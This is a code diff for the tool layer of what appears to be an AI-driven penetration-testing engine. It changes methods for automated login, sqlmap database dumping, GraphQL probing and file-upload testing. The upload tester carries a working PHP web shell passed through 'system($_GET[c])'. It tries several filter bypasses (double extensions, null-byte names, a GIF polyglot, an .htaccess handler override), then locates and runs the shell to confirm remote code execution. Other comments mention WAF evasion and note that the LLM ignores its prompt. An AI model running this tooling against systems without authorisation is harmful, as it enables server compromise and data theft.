@@ -47,6 +47,8 @@ class ToolExecutor:
     _URL_UNSAFE_METACHARS = re.compile(r'[;|`$\(\)\{\}<>]')
 
     def __init__(self):
+        self._dumped_urls = getattr(self, '_dumped_urls', set())
+        self._tested_targets = getattr(self, '_tested_targets', set())
         self._ensure_ssh()
         self._scope_manager: Optional[Any] = None  # Set by engine (ScopeManager)
         self._engine_ref: Optional[Any] = None     # Back-reference to AgenticPentestEngine
@@ -537,60 +539,6 @@ class ToolExecutor:
         return True, self._truncate(out or err)
 
     # -- A.2: Authenticated scanning --
-    def _tool_login(self, args: dict) -> tuple[bool, str]:
-        """A.2: Automated authentication — GET the login page, extract a CSRF/anti-forgery
-        token if present, POST the credentials, capture the session cookie into the shared
-        auth jar; from then on ALL requests are authenticated. Unlocks vulns behind login."""
-        url = self._validate_url(args.get("url", ""))
-        if not url:
-            return False, "ERROR: Invalid login URL"
-        username = str(args.get("username", "test"))
-        password = str(args.get("password", "test"))
-        user_field = re.sub(r'[^A-Za-z0-9_\-\[\]]', '', str(args.get("user_field", "username")))[:40] or "username"
-        pass_field = re.sub(r'[^A-Za-z0-9_\-\[\]]', '', str(args.get("pass_field", "password")))[:40] or "password"
-        extra = str(args.get("extra_data", ""))
-        # ToolExecutor has no session_id (that lives on the engine), so this used to resolve to a
-        # constant 'scan' and parallel scans shared /tmp/scanner_auth_scan.txt. Prefer the engine's
-        # session_id, else the per-scan tmp tag — never a shared constant.
-        _sid = re.sub(r'[^A-Za-z0-9_]', '', str(getattr(getattr(self, '_engine_ref', None), 'session_id', '') or self._tmp_tag))[:40] or self._tmp_tag
-        jar = f"/tmp/scanner_auth_{_sid}.txt"
-
-        # 1) GET the login page (persist cookies to the jar) and read it for a CSRF token.
-        page, _, _ = self._ssh(f"curl -s -c {jar} -b {jar} {self._sanitize_shell_arg(url)}", timeout=20)
-        csrf_field, csrf_val = self._extract_csrf(page or "")
-
-        # 2) Build the POST body (URL-encoded), including the CSRF token if found.
-        import urllib.parse as _up
-        parts = [f"{user_field}={_up.quote(username)}", f"{pass_field}={_up.quote(password)}"]
-        if csrf_field and csrf_val:
-            parts.append(f"{csrf_field}={_up.quote(csrf_val)}")
-        if extra:
-            parts.append(extra)
-        data = "&".join(parts)
-
-        # 3) POST the login (send + persist cookies), following redirects.
-        out, err, code = self._ssh(
-            f"curl -s -i -L -b {jar} -c {jar} -X POST "
-            f"-H 'Content-Type: application/x-www-form-urlencoded' "
-            f"-d {self._sanitize_shell_arg(data)} {self._sanitize_shell_arg(url)}", timeout=30)
-
-        # 4) Load session cookies from the jar into the shared auth jar used by every request.
-        jar_txt, _, _ = self._ssh(f"cat {jar} 2>/dev/null", timeout=10)
-        loaded = self._load_cookie_jar(jar_txt or "")
-        body = (out or "") + (err or "")
-        failed = bool(re.search(r'(?i)(login failed|invalid (password|credential|user)|incorrect password|authentication failed)', body))
-        if loaded and not failed:
-            self._auth_cookies.update(loaded)
-            self._last_authenticated = True
-            msg = (f"Logged in to {url} as '{username}'. Session cookies captured: {list(loaded.keys())}. "
-                   f"ALL subsequent requests are now AUTHENTICATED — re-crawl (fetch_page) authenticated-only "
-                   f"pages and test them for IDOR/BOLA, privilege escalation, and hidden params.")
-            if csrf_field:
-                msg += f" (CSRF token '{csrf_field}' handled.)"
-            return True, msg
-        return False, (f"Login POST sent to {url} but no valid session was captured. "
-                       f"Try different user_field/pass_field names or credentials. "
-                       f"Response head: {self._truncate(body, 300)}")
 
     def _extract_csrf(self, html: str) -> tuple[str, str]:
         """Extract a CSRF/anti-forgery token from a login page (ASP.NET __RequestVerificationToken/
@@ -1223,6 +1171,10 @@ class ToolExecutor:
         url = self._validate_url(args.get("url", ""), require_params=True)
         if not url:
             return False, "ERROR: Invalid URL or missing ?param=value. Use sqlmap_forms instead."
+        if self._already_tested("sqlmap_url", url, args.get("param", "")):
+            return True, ("[*] sqlmap_url SKIPPED — this endpoint/param was already sqlmap-tested this "
+                          "session. sqlmap is heavy (minutes/run); re-running wastes the scan. Move to a "
+                          "DIFFERENT endpoint/param, or use the fast native sqli_test for a quick re-check.")
         level = min(5, max(1, int(args.get("level", 3))))
         risk = min(3, max(1, int(args.get("risk", 2))))
         tamper = re.sub(r'[^a-zA-Z0-9_,]', '', args.get("tamper", ""))
@@ -1303,6 +1255,19 @@ class ToolExecutor:
             return False, "ERROR: Invalid URL"
         table = args.get("table", "")
         db = args.get("db", "")
+        # HARD dedup guard: each sqlmap_dump internally fires up to ~6 sqlmap runs, each up to
+        # 300s. Enforce one dump per URL/param-set/db/table in code (the LLM ignores the prompt).
+        try:
+            _p = urlparse(url)
+            _pnames = ",".join(sorted(k for k in parse_qs(_p.query))) if _p.query else ""
+            dump_key = f"{_p.scheme}://{_p.netloc}{_p.path}?{_pnames}|db={db}|t={table}"
+        except Exception:
+            dump_key = f"{url}|db={db}|t={table}"
+        if dump_key in self._dumped_urls:
+            return True, (f"[*] sqlmap_dump SKIPPED — this URL/param-set was already dumped this "
+                          f"session ({url}). Re-dumping wastes ~minutes for no new data; use the "
+                          f"earlier dump output, or target a DIFFERENT db/table/URL.")
+        self._dumped_urls.add(dump_key)
         # If web_audit already CONFIRMED the SQLi here, feed sqlmap the proven param/technique + a
         # higher level so the --dbs step can actually FIND the injection (at default level/risk it
         # said "not injectable" on a param we had verified, e.g. testasp showforum.asp?id).
@@ -1985,75 +1950,6 @@ class ToolExecutor:
         return True, self._truncate("\n".join(results) or "AD enumeration tools not available")
 
     # -- H1: GraphQL Introspection --
-    def _tool_graphql_test(self, args: dict) -> tuple[bool, str]:
-        """Test GraphQL endpoint for introspection, batch queries, subscriptions, and common vulnerabilities."""
-        url = self._validate_url(args.get("url", ""))
-        if not url:
-            return False, "ERROR: Invalid URL"
-        cookie = self._get_cookie_flag()
-        auth = self._get_auth_header_flags()
-        
-        # Test common GraphQL endpoints
-        endpoints = [url] if "graphql" in url.lower() else [
-            f"{url}/graphql", f"{url}/graphiql", f"{url}/api/graphql",
-            f"{url}/v1/graphql", f"{url}/query",
-        ]
-        
-        introspection_query = '{"query":"{ __schema { types { name fields { name type { name } } } } }"}'
-        
-        results = []
-        gql_endpoint = None
-        for ep in endpoints:
-            out, err, code = self._ssh(
-                f"curl -s -X POST {self._sanitize_shell_arg(ep)} -H 'Content-Type: application/json' "
-                f"-d {self._sanitize_shell_arg(introspection_query)}{cookie}{auth} 2>/dev/null | head -200",
-                timeout=20)
-            resp = out or err or ""
-            if "__schema" in resp or "__type" in resp:
-                results.append(f"[!!!] GraphQL INTROSPECTION ENABLED at {ep}!")
-                results.append(resp[:2000])
-                gql_endpoint = ep
-                break
-            elif "graphql" in resp.lower() or "query" in resp.lower():
-                results.append(f"[*] GraphQL endpoint found at {ep} but introspection may be disabled.")
-                gql_endpoint = ep
-
-        if gql_endpoint:
-            # Test batch query DoS (query batching / alias-based)
-            batch_query = '[{"query":"{ __typename }"},{"query":"{ __typename }"},{"query":"{ __typename }"}]'
-            out_b, _, _ = self._ssh(
-                f"curl -s -X POST {self._sanitize_shell_arg(gql_endpoint)} -H 'Content-Type: application/json' "
-                f"-d {self._sanitize_shell_arg(batch_query)}{cookie}{auth} 2>/dev/null | head -100",
-                timeout=15)
-            resp_b = out_b or ""
-            if "__typename" in resp_b and resp_b.count("__typename") >= 2:
-                results.append("[!] GraphQL BATCH QUERIES accepted — potential DoS/rate-limit bypass")
-
-            # Test deeply nested query (resource exhaustion)
-            nested = '{"query":"{ __schema { types { fields { type { fields { type { name } } } } } } }"}'
-            out_n, _, _ = self._ssh(
-                f"curl -s -X POST {self._sanitize_shell_arg(gql_endpoint)} -H 'Content-Type: application/json' "
-                f"-d {self._sanitize_shell_arg(nested)}{cookie}{auth} 2>/dev/null | head -50",
-                timeout=15)
-            resp_n = out_n or ""
-            if "error" not in resp_n.lower() and len(resp_n) > 50:
-                results.append("[!] Deep nested query accepted — no query depth limit detected")
-
-            # Test GraphQL subscriptions (WebSocket upgrade at GraphQL endpoint)
-            sub_url = gql_endpoint.replace("http://", "ws://").replace("https://", "wss://")
-            out_s, _, _ = self._ssh(
-                f"curl -s -i -H 'Upgrade: websocket' -H 'Connection: Upgrade' "
-                f"-H 'Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==' "
-                f"-H 'Sec-WebSocket-Version: 13' "
-                f"-H 'Sec-WebSocket-Protocol: graphql-ws' "
-                f"{self._sanitize_shell_arg(gql_endpoint)} 2>/dev/null | head -20",
-                timeout=10)
-            resp_s = out_s or ""
-            if "101" in resp_s or "switching" in resp_s.lower():
-                results.append(f"[!] GraphQL SUBSCRIPTIONS active (WebSocket) at {gql_endpoint}")
-                results.append("[*] Test subscription auth separately for data leakage")
-
-        return True, "\n".join(results) if results else "[*] No GraphQL endpoints found."
 
     # -- gRPC Reflection Testing --
     def _tool_grpc_test(self, args: dict) -> tuple[bool, str]:
@@ -2250,76 +2146,6 @@ class ToolExecutor:
                 if flags else "[privesc_enum] no obvious quick-win; review the full sweep below.")
         return True, head + "\n\n" + self._truncate(raw, 3000)
 
-    def _tool_file_upload_test(self, args: dict) -> tuple[bool, str]:
-        """Test file upload AND close the loop: upload a PHP web shell with a unique command canary,
-        then LOCATE the stored file and execute a command to CONFIRM RCE. The `_EXEC` canary can
-        only appear in the response if the server actually ran system() — so no false positives from
-        the file being served as text."""
-        import uuid as _uuid
-        from urllib.parse import urlparse, urljoin
-        url = self._validate_url(args.get("url", ""))
-        if not url:
-            return False, "ERROR: Invalid URL"
-        field_name = args.get("field", "file")
-        cookie = self._get_cookie_flag()
-        auth = self._get_auth_header_flags()
-        tag = _uuid.uuid4().hex[:10]
-        canary = "RCE" + tag                       # appears if the PHP echo runs
-        exec_canary = canary + "EXEC"              # appears ONLY if system() ran the injected cmd
-        shell_body = f"<?php echo '{canary}'; if(isset($_GET['c'])) system($_GET['c']); ?>"
-
-        tests = [
-            (f"z{tag}.php", shell_body, "application/x-php"),
-            (f"z{tag}.phtml", shell_body, "application/x-php"),
-            (f"z{tag}.php.jpg", shell_body, "image/jpeg"),
-            (f"z{tag}.pHp", shell_body, "image/jpeg"),
-            (".htaccess", "AddType application/x-httpd-php .jpg", "text/plain"),
-        ]
-        results, uploaded = [], []
-        for filename, content, mime in tests:
-            out, err, code = self._ssh(
-                f"curl -s -X POST {self._sanitize_shell_arg(url)} "
-                f"-F {self._sanitize_shell_arg(f'{field_name}=@-;filename={filename};type={mime}')} "
-                f"<<< {self._sanitize_shell_arg(content)}{cookie}{auth} 2>/dev/null | head -c 800",
-                timeout=20)
-            resp = out or err or ""
-            accepted = any(k in resp.lower() for k in ("success", "upload", "complete", "saved")) or filename in resp
-            results.append(f"[{'!' if accepted else '*'}] {filename} ({mime}) -> {resp[:120]}")
-            if filename.lower().endswith((".php", ".phtml", ".php.jpg")):
-                uploaded.append((filename, resp))
-
-        # LOCATE + EXECUTE the shell to confirm RCE
-        p = urlparse(url)
-        root = f"{p.scheme}://{p.netloc}"
-        dirs = [url.rsplit("/", 1)[0] + "/"] + [f"{root}/{d}/" for d in
-                ("uploads", "upload", "files", "file", "images", "img", "media",
-                 "attachments", "data", "userfiles", "assets")]
-        # honor any absolute path the upload response revealed
-        for _fn, _resp in uploaded:
-            m = re.search(r"(https?://[^\s\"'<>]+?" + re.escape(_fn) + r")", _resp or "")
-            if m:
-                dirs.insert(0, m.group(1).rsplit("/", 1)[0] + "/")
-        attempts = 0
-        for filename, _resp in uploaded:
-            for d in list(dict.fromkeys(dirs)):
-                if attempts >= 18:
-                    break
-                attempts += 1
-                shell_url = urljoin(d, filename)
-                out, _e, _c = self._ssh(
-                    f"curl -s -m 12 {self._sanitize_shell_arg(shell_url + '?c=echo ' + exec_canary)}"
-                    f"{cookie}{auth} 2>/dev/null | head -c 400", timeout=15)
-                body = out or ""
-                if exec_canary in body:
-                    return True, (f"[!!!] REMOTE CODE EXECUTION via file upload — the uploaded PHP shell "
-                                  f"ran an OS command.\nShell: {shell_url}\nProof: 'echo {exec_canary}' "
-                                  f"executed and returned. Run commands with ?c=<cmd>.")
-                if canary in body and "<?php" not in body.lower() and "echo '" not in body:
-                    return True, (f"[!!!] PHP CODE EXECUTION via file upload — the uploaded PHP was served "
-                                  f"and EXECUTED (echo canary fired, source not shown).\nShell: {shell_url}\n"
-                                  f"Add ?c=<cmd> for OS command execution.")
-        return True, ("[*] File upload tested; no confirmed RCE (shell not located/executed — try a "
-                      f"different field/dir).\n" + "\n".join(results))
 
     # -- H12: HTTP Method Testing --
     def _tool_http_methods_test(self, args: dict) -> tuple[bool, str]:
@@ -3036,32 +2862,6 @@ class ToolExecutor:
         return True, "\n".join(analysis) + f"\n{self._truncate(result)}"
 
     # -- M12: Set Auth Cookies --
-    def _tool_set_auth(self, args: dict) -> tuple[bool, str]:
-        """Set authentication cookies/headers for authenticated scanning."""
-        cookies_str = args.get("cookies", "")
-        headers_str = args.get("headers", "")
-        
-        if cookies_str:
-            for cookie in cookies_str.split(";"):
-                cookie = cookie.strip()
-                if "=" in cookie:
-                    k, v = cookie.split("=", 1)
-                    self._auth_cookies[k.strip()] = v.strip()
-        
-        if headers_str:
-            for header in headers_str.split("|"):
-                header = header.strip()
-                if ":" in header:
-                    k, v = header.split(":", 1)
-                    self._auth_headers[k.strip()] = v.strip()
-        
-        # M12: Propagate auth to engine
-        if hasattr(self, '_engine_ref') and self._engine_ref:
-            self._engine_ref._auth_cookies.update(self._auth_cookies)
-            self._engine_ref._auth_headers.update(self._auth_headers)
-        
-        result = f"Auth configured: {len(self._auth_cookies)} cookies, {len(self._auth_headers)} headers"
-        return True, result
 
     # -- Login and capture session --
     def _tool_login_and_scan(self, args: dict) -> tuple[bool, str]:
@@ -5749,4 +5549,266 @@ class ToolExecutor:
             lines.append("\nDiscovered URLs (sample):")
             lines.extend(f"  {u}" for u in discovered[:25])
         return True, self._truncate("\n".join(lines), 9000)
+
+    _CRAWL_AVOID = ("logout", "signout", "sign-out", "log-out", "delete", "destroy", "/api/logout")
+
+    def _tool_graphql_test(self, args: dict) -> tuple[bool, str]:
+        """Test GraphQL endpoint for introspection, batch queries, subscriptions, and common vulnerabilities."""
+        url = self._validate_url(args.get("url", ""))
+        if not url:
+            return False, "ERROR: Invalid URL"
+        _json_ct = {"Content-Type": "application/json"}
+
+        # Test common GraphQL endpoints
+        endpoints = [url] if "graphql" in url.lower() else [
+            f"{url}/graphql", f"{url}/graphiql", f"{url}/api/graphql",
+            f"{url}/v1/graphql", f"{url}/query",
+        ]
+
+        introspection_query = '{"query":"{ __schema { types { name fields { name type { name } } } } }"}'
+
+        results = []
+        gql_endpoint = None
+        for ep in endpoints:
+            # _curl adds session + WAF-evasion so introspection isn't blocked by a WAF.
+            out, err, code = self._curl(
+                ep, method="POST", data=introspection_query, headers=_json_ct,
+                include_response_headers=False, follow=False, post_pipe="| head -200", timeout=20)
+            resp = out or err or ""
+            if "__schema" in resp or "__type" in resp:
+                results.append(f"[!!!] GraphQL INTROSPECTION ENABLED at {ep}!")
+                results.append(resp[:2000])
+                gql_endpoint = ep
+                break
+            elif "graphql" in resp.lower() or "query" in resp.lower():
+                results.append(f"[*] GraphQL endpoint found at {ep} but introspection may be disabled.")
+                gql_endpoint = ep
+
+        if gql_endpoint:
+            # Test batch query DoS (query batching / alias-based)
+            batch_query = '[{"query":"{ __typename }"},{"query":"{ __typename }"},{"query":"{ __typename }"}]'
+            out_b, _, _ = self._curl(
+                gql_endpoint, method="POST", data=batch_query, headers=_json_ct,
+                include_response_headers=False, follow=False, post_pipe="| head -100", timeout=15)
+            resp_b = out_b or ""
+            if "__typename" in resp_b and resp_b.count("__typename") >= 2:
+                results.append("[!] GraphQL BATCH QUERIES accepted — potential DoS/rate-limit bypass")
+
+            # Test deeply nested query (resource exhaustion)
+            nested = '{"query":"{ __schema { types { fields { type { fields { type { name } } } } } } }"}'
+            out_n, _, _ = self._curl(
+                gql_endpoint, method="POST", data=nested, headers=_json_ct,
+                include_response_headers=False, follow=False, post_pipe="| head -50", timeout=15)
+            resp_n = out_n or ""
+            if "error" not in resp_n.lower() and len(resp_n) > 50:
+                results.append("[!] Deep nested query accepted — no query depth limit detected")
+
+            # Test GraphQL subscriptions (WebSocket upgrade at GraphQL endpoint)
+            sub_url = gql_endpoint.replace("http://", "ws://").replace("https://", "wss://")
+            out_s, _, _ = self._ssh(
+                f"curl -s -i -H 'Upgrade: websocket' -H 'Connection: Upgrade' "
+                f"-H 'Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==' "
+                f"-H 'Sec-WebSocket-Version: 13' "
+                f"-H 'Sec-WebSocket-Protocol: graphql-ws' "
+                f"{self._sanitize_shell_arg(gql_endpoint)} 2>/dev/null | head -20",
+                timeout=10)
+            resp_s = out_s or ""
+            if "101" in resp_s or "switching" in resp_s.lower():
+                results.append(f"[!] GraphQL SUBSCRIPTIONS active (WebSocket) at {gql_endpoint}")
+                results.append("[*] Test subscription auth separately for data leakage")
+
+        return True, "\n".join(results) if results else "[*] No GraphQL endpoints found."
+
+    def _tool_file_upload_test(self, args: dict) -> tuple[bool, str]:
+        """Deep unrestricted-file-upload test that VERIFIES code execution, not just
+        acceptance. Uploads a PHP web-shell (echoing a unique canary) under a matrix
+        of extension/content-type/magic-byte bypasses, harvests any stored path from
+        the response, then fetches the uploaded file across common upload dirs and
+        confirms the canary is EXECUTED (returned without the <?php source) → RCE.
+        Auth-aware. Args: url, field."""
+        import uuid as _uuid
+        import urllib.parse as _up
+        url = self._validate_url(args.get("url", ""))
+        if not url:
+            return False, "ERROR: Invalid URL"
+        field = args.get("field", "file")
+        cookie = self._get_cookie_flag()
+        auth = self._get_auth_header_flags()
+        canary = "up" + _uuid.uuid4().hex[:8]
+        php_shell = f"<?php echo '{canary}'; if(isset($_GET['c']))system($_GET['c']); ?>"
+        gif_poly = f"GIF89a;\n{php_shell}"
+
+        # (filename, content, mime) — extension / double-ext / null-byte / case /
+        # trailing-dot / magic-byte / .htaccess bypasses.
+        tests = [
+            (f"{canary}.php", php_shell, "application/x-php"),
+            (f"{canary}.php.jpg", php_shell, "image/jpeg"),
+            (f"{canary}.phtml", php_shell, "application/octet-stream"),
+            (f"{canary}.pHp", php_shell, "image/png"),
+            (f"{canary}.php%00.jpg", php_shell, "image/jpeg"),
+            (f"{canary}.php.", php_shell, "application/x-php"),
+            (f"{canary}.phar", php_shell, "image/jpeg"),
+            (f"{canary}.gif", gif_poly, "image/gif"),
+            (f"{canary}.svg", f'<svg xmlns="http://www.w3.org/2000/svg"><script>/*{canary}*/</script></svg>', "image/svg+xml"),
+            (".htaccess", "AddType application/x-httpd-php .jpg", "text/plain"),
+        ]
+
+        uploaded_paths, accepted = set(), []
+        for filename, content, mime in tests:
+            spec = f"{field}=@-;filename={filename};type={mime}"
+            out, err, _ = self._ssh(
+                f"curl -s -X POST {self._sanitize_shell_arg(url)} "
+                f"-F {self._sanitize_shell_arg(spec)}{cookie}{auth} "
+                f"<<< {self._sanitize_shell_arg(content)} 2>/dev/null | head -80",
+                timeout=20)
+            resp = out or err or ""
+            for m in re.finditer(r'([/\w.\-]+\.(?:php[3457]?|phtml|phar|jpg|png|gif|svg))', resp):
+                uploaded_paths.add(m.group(1))
+            if canary.lower() in resp.lower() or "success" in resp.lower() or "uploaded" in resp.lower():
+                accepted.append(filename)
+
+        # Build candidate execution URLs: harvested paths + common upload directories.
+        pu = _up.urlparse(url)
+        origin = f"{pu.scheme}://{pu.netloc}"
+        dir_base = origin + (pu.path.rsplit("/", 1)[0] if "/" in pu.path else "")
+        candidates = set()
+        for p in uploaded_paths:
+            if p.startswith("http"):
+                candidates.add(p)
+            elif p.startswith("/"):
+                candidates.add(origin + p)
+            else:
+                candidates.add(f"{dir_base}/{p}")
+        exec_names = [t[0].split("%00")[0] for t in tests if t[0].endswith((".php", ".phtml", ".phar", ".gif", ".jpg"))]
+        for d in ("uploads", "upload", "files", "file", "images", "img", "media", "tmp", "avatars", "documents", "assets"):
+            for nm in exec_names:
+                candidates.add(f"{origin}/{d}/{nm}")
+                candidates.add(f"{dir_base}/{d}/{nm}")
+
+        # Verify EXECUTION: canary returned bare (not the <?php source, not the echo literal).
+        for c in list(candidates)[:30]:
+            cu = self._validate_url(c)
+            if not cu:
+                continue
+            out, _, _ = self._curl(cu, include_response_headers=False, follow=False, timeout=10)
+            body = out or ""
+            if canary in body and "<?php" not in body and f"'{canary}'" not in body:
+                return True, self._truncate(
+                    f"[!!!] FILE UPLOAD → RCE CONFIRMED! The uploaded PHP web-shell EXECUTES at:\n{cu}\n"
+                    f"Canary '{canary}' was returned as executed output (source not shown).\n"
+                    f"Append ?c=<command> for arbitrary command execution.")
+
+        if accepted:
+            msg = f"[!] File upload accepts dangerous file types: {', '.join(accepted[:8])}.\n"
+            if uploaded_paths:
+                msg += f"Stored path(s) seen in response: {', '.join(list(uploaded_paths)[:6])}.\n"
+            msg += ("Execution NOT auto-confirmed — locate the upload dir and fetch the shell "
+                    "(or check if it is served with a code content-type). Still a likely finding.")
+            return True, self._truncate(msg)
+        return True, "[*] No dangerous file upload confirmed (uploads rejected and no shell executed)."
+
+    def _tool_login(self, args: dict) -> tuple[bool, str]:
+        """A.2: Automated authentication — GET the login page, extract a CSRF/anti-forgery
+        token if present, POST the credentials, capture the session cookie into the shared
+        auth jar; from then on ALL requests are authenticated. Unlocks vulns behind login."""
+        url = self._validate_url(args.get("url", ""))
+        if not url:
+            return False, "ERROR: Invalid login URL"
+        username = str(args.get("username", "test"))
+        password = str(args.get("password", "test"))
+        user_field = re.sub(r'[^A-Za-z0-9_\-\[\]]', '', str(args.get("user_field", "username")))[:40] or "username"
+        pass_field = re.sub(r'[^A-Za-z0-9_\-\[\]]', '', str(args.get("pass_field", "password")))[:40] or "password"
+        extra = str(args.get("extra_data", ""))
+        _sid = re.sub(r'[^A-Za-z0-9_]', '', str(getattr(self, 'session_id', 'scan')))[:40] or 'scan'
+        jar = f"/tmp/scanner_auth_{_sid}.txt"
+
+        # 1) GET the login page (persist cookies to the jar) and read it for a CSRF token.
+        page, _, _ = self._ssh(f"curl -s -c {jar} -b {jar} {self._sanitize_shell_arg(url)}", timeout=20)
+        csrf_field, csrf_val = self._extract_csrf(page or "")
+
+        # 2) Build the POST body (URL-encoded), including the CSRF token if found.
+        import urllib.parse as _up
+        parts = [f"{user_field}={_up.quote(username)}", f"{pass_field}={_up.quote(password)}"]
+        if csrf_field and csrf_val:
+            parts.append(f"{csrf_field}={_up.quote(csrf_val)}")
+        if extra:
+            parts.append(extra)
+        data = "&".join(parts)
+
+        # 3) POST the login (send + persist cookies), following redirects.
+        out, err, code = self._ssh(
+            f"curl -s -i -L -b {jar} -c {jar} -X POST "
+            f"-H 'Content-Type: application/x-www-form-urlencoded' "
+            f"-d {self._sanitize_shell_arg(data)} {self._sanitize_shell_arg(url)}", timeout=30)
+
+        # 4) Load session cookies from the jar into the shared auth jar used by every request.
+        jar_txt, _, _ = self._ssh(f"cat {jar} 2>/dev/null", timeout=10)
+        loaded = self._load_cookie_jar(jar_txt or "")
+        body = (out or "") + (err or "")
+        failed = bool(re.search(r'(?i)(login failed|invalid (password|credential|user)|incorrect password|authentication failed)', body))
+        if loaded and not failed:
+            self._auth_cookies.update(loaded)
+            self._last_authenticated = True
+            msg = (f"Logged in to {url} as '{username}'. Session cookies captured: {list(loaded.keys())}. "
+                   f"ALL subsequent requests are now AUTHENTICATED.")
+            if csrf_field:
+                msg += f" (CSRF token '{csrf_field}' handled.)"
+            # Auto-map the authenticated surface right now so the exploitation phase
+            # has post-login params/forms in the KB without waiting for the LLM to
+            # think of re-crawling (most real vulns are behind this login).
+            recrawl = str(args.get("recrawl", "true")).lower() not in ("false", "0", "no")
+            if recrawl:
+                msg += self._post_auth_recrawl()
+            return True, msg
+        return False, (f"Login POST sent to {url} but no valid session was captured. "
+                       f"Try different user_field/pass_field names or credentials. "
+                       f"Response head: {self._truncate(body, 300)}")
+
+    def _tool_set_auth(self, args: dict) -> tuple[bool, str]:
+        """Set authentication cookies/headers for authenticated scanning."""
+        cookies_str = args.get("cookies", "")
+        headers_str = args.get("headers", "")
+        
+        if cookies_str:
+            for cookie in cookies_str.split(";"):
+                cookie = cookie.strip()
+                if "=" in cookie:
+                    k, v = cookie.split("=", 1)
+                    self._auth_cookies[k.strip()] = v.strip()
+        
+        if headers_str:
+            for header in headers_str.split("|"):
+                header = header.strip()
+                if ":" in header:
+                    k, v = header.split(":", 1)
+                    self._auth_headers[k.strip()] = v.strip()
+        
+        # M12: Propagate auth to engine
+        if hasattr(self, '_engine_ref') and self._engine_ref:
+            self._engine_ref._auth_cookies.update(self._auth_cookies)
+            self._engine_ref._auth_headers.update(self._auth_headers)
+
+        result = f"Auth configured: {len(self._auth_cookies)} cookies, {len(self._auth_headers)} headers"
+        # Map the authenticated surface now that a session is set.
+        recrawl = str(args.get("recrawl", "true")).lower() not in ("false", "0", "no")
+        if recrawl and (self._auth_cookies or self._auth_headers):
+            result += self._post_auth_recrawl()
+        return True, result
+
+    def _post_auth_recrawl(self, max_pages: int = 15) -> str:
+        """After a successful authentication, immediately map the AUTHENTICATED
+        attack surface so the exploitation phase can reach post-login endpoints —
+        where most real-world bugs live. Best-effort: never fails the login."""
+        try:
+            base = self._get_target()
+            if not base:
+                return ""
+            ok, out = self._tool_crawl_and_extract_params({"url": base, "max_pages": max_pages})
+            if ok and out:
+                first = out.splitlines()[0] if out else ""
+                return f"\n[authed re-crawl] {first} Authenticated params are now in the KB — test them."
+        except Exception as _e:
+            logger.debug(f"[post-auth recrawl] {_e}")
+        return ""
+
 
